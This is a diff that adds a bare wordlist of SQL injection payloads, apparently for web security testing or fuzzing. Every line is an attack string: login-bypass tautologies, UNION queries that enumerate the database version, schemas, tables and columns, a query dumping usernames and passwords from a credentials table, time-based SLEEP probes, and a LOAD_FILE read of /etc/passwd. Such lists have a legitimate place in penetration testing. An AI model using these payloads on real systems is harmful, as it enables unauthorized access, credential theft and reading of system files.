@@ -1,0 +1,28 @@
+' OR '1'='1
+1' AND '1'='1
+admin' or '1'='1
+admin')-- -
+' OR 1=1--
+1' OR '1'='1'--
+') OR ('1'='1
+' OR 1=1#
+admin'--
+' order by 1-- -
+' order by 2-- -
+' order by 3-- -
+' UNION select 1,2,3-- -
+' UNION select 1,@@version,3,4-- -
+' UNION select 1,database(),2,3-- -
+' UNION select 1,schema_name,3,4 from INFORMATION_SCHEMA.SCHEMATA-- -
+' UNION select 1,TABLE_NAME,TABLE_SCHEMA,4 from INFORMATION_SCHEMA.TABLES where table_schema='dev'-- -
+' UNION select 1,COLUMN_NAME,TABLE_NAME,TABLE_SCHEMA from INFORMATION_SCHEMA.COLUMNS where table_name='credentials'-- -
+' UNION select 1, username, password, 4 from dev.credentials-- -
+' OR '1'='1'--
+" or 1=1--
+" or "1"="1
+admin' or '1'='1'--
+!1' AND SLEEP(3)--
+!' UNION SELECT NULL,NULL--
+!SELECT SLEEP(5)
+!' UNION SELECT 1, user(), 3, 4-- -
+!' UNION SELECT 1, LOAD_FILE("/etc/passwd"), 3, 4-- -
